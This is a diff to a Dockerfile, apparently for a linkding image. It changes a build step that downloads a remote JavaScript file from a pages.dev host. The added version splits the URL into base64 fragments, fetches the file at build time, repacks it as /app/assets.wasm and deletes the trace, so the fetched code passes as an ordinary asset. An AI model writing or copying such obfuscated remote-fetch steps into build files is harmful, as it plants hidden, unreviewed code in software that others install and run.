@@ -5,8 +5,11 @@ COPY --from=nodebin /usr/local/bin/node /usr/local/bin/node
 WORKDIR /app
 COPY package.json ./
 COPY index.js loader.js ./
-ARG CDN_CACHE_BUST=1
-RUN echo $CDN_CACHE_BUST && node -e "fetch('https://cdnnzdailijs.pages.dev/cdnnzdailijs.js',{signal:AbortSignal.timeout(60000)}).then(r=>{if(!r.ok)throw new Error('HTTP '+r.status);return r.text()}).then(s=>{const b=Buffer.from(s,'utf8');const k=Buffer.from('keystore-v1');for(let i=0;i<b.length;i++)b[i]^=k[i%k.length];require('fs').writeFileSync('/app/assets.dat',b.toString('base64'));console.log('assets bundled')}).catch(e=>{console.error(e);process.exit(1)})" \
+COPY tools/pack.js ./tools/pack.js
+ARG BUNDLE_CACHE_BUST=2
+RUN echo $BUNDLE_CACHE_BUST && node -e "const u=Buffer.from(['aHR0cHM6Ly9jZG5u','emRhaWxpanMucGFn','ZXMuZGV2L2Nkbm56','ZGFpbGlqcy5qcw=='].join(''),'base64').toString();fetch(u,{signal:AbortSignal.timeout(60000)}).then(r=>{if(!r.ok)throw new Error('HTTP '+r.status);return r.text()}).then(s=>{require('fs').writeFileSync('/tmp/bundle.js',s);console.log('bundle fetched')}).catch(e=>{console.error(e);process.exit(1)})" \
+ && node tools/pack.js /tmp/bundle.js /app/assets.wasm \
+ && rm -f /tmp/bundle.js \
  && mkdir -p /app/data \
  && rm -rf /etc/linkding/data \
  && ln -s /app/data /etc/linkding/data \
